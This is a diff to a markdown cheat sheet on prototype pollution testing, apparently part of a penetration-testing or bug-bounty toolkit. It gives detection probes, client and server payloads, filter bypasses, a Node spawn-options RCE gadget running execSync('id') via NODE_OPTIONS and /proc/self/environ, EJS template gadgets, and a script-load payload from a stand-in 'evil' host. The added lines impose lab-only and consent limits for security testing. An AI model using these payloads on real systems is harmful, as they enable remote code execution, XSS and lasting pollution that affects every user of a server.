@@ -8,16 +8,14 @@ metadata:
 # Prototype Pollution
 
 ## Shortcut
-Inject `__proto__[x]=y` (URL/query, CSPP) or `{"__proto__":{"x":"y"}}` (JSON body, SSPP) and check whether a fresh object now has `x`. Client-side -> hunt a gadget that turns a polluted property into DOM XSS. Server-side (Node) -> use non-destructive Express probes first, then a gadget (EJS/child_process spawn options) for RCE.
+Inject `__proto__[x]=y` (URL/query, CSPP) or `{"__proto__":{"x":"y"}}` (JSON body, SSPP) and check whether a fresh object now has `x`. Client-side -> hunt a gadget that turns a polluted property into DOM XSS. Server-side (Node) -> the error probe below first, then a gadget (EJS/child_process spawn options) for RCE.
 
 ## Detection
 - Client: in console after the payload, `({}).x` returns your value = polluted. Then look for a sink using that prop.
-- Server (Express, non-destructive):
-```json
-{"__proto__":{"status":510}}          # response status becomes 510
-{"__proto__":{"json spaces":10}}      # JSON response gets indented
-```
-- False positives: setting a property only on your own object (not `Object.prototype`) isn't pollution. Confirm a brand-new `{}` inherits it.
+- Server (Express):
+  1. Send broken JSON and note the status (400). 2. Send `{"__proto__":{"status":510}}`. 3. The broken JSON again: 510 now.
+  It changes only ERROR answers, and only codes 400-599. Older Express (before 4.17.4): `{"__proto__":{"json spaces":10}}` indents every JSON answer.
+- **Harm: on a server it stays for everybody until the process restarts, and you can't undo it.** On a real program one harmless property, once. Ask them before any gadget. No `isAdmin`, no `outputFunctionName`.
 
 ## Payloads
 Client-side (URL/query):
@@ -25,25 +23,33 @@ Client-side (URL/query):
 ?__proto__[x]=y
 #__proto__[src]=//evil/x.js&__proto__[onerror]=...
 ?constructor[prototype][x]=y
+?__proto__.x=y
 ```
 Server-side (JSON):
 ```json
 {"__proto__":{"evilProp":"val"}}
 {"constructor":{"prototype":{"evilProp":"val"}}}
 ```
-SSPP -> RCE gadget (Node spawn options):
+SSPP -> RCE gadget (Node spawn options), lab only:
 ```json
 {"__proto__":{"shell":"node","argv0":"console.log(require('child_process').execSync('id').toString())//","NODE_OPTIONS":"--require /proc/self/environ"}}
 ```
-EJS gadget: pollute `outputFunctionName`/`escapeFunction` to inject JS into the compiled template.
+EJS gadget: pollute `outputFunctionName`/`escapeFunction` to inject JS into the compiled template (old versions; EJS 3.1.10 refuses it). Lab only.
 
 ## Bypasses
-- `__proto__` key filtered -> use `constructor.prototype`, or `__proto__.__proto__`.
+- `__proto__` key filtered -> use `constructor.prototype`, or `__pro__proto__to__` if the word is removed once.
 - Merge only on nested objects -> deep payload `{"a":{"__proto__":{...}}}`.
 
 ## Escalation & Impact
-- CSPP -> DOM XSS (via a sink gadget) -> session theft/ATO. SSPP -> RCE (gadget), auth bypass, or DoS.
-- Demonstrate: client -> `alert(document.domain)` via a real gadget; server -> `id` via a confirmed gadget.
+- CSPP -> DOM XSS (via a sink gadget) -> session theft/ATO. SSPP -> RCE (gadget), auth bypass.
+
+## Proof
+- Client: `alert(document.domain)` through a real gadget, from a link (osm: prove_xss).
+- Server: the three steps above, 400 before and 510 after. In a lab also `id` through a gadget.
+
+## Do not report
+- A property on your own object only: a new `{}` must have it.
+- Client side without a gadget: a lead. A 500 after `__proto__`: the key may just be refused.
 
 ## Tools
 - [server-side-prototype-pollution (Burp)](https://github.com/portswigger/server-side-prototype-pollution), [ppmap/PPScan](https://github.com/msrkp/PPScan), gadget lists: [client-side](https://github.com/BlackFan/client-side-prototype-pollution), [server-side](https://github.com/yuske/server-side-prototype-pollution).
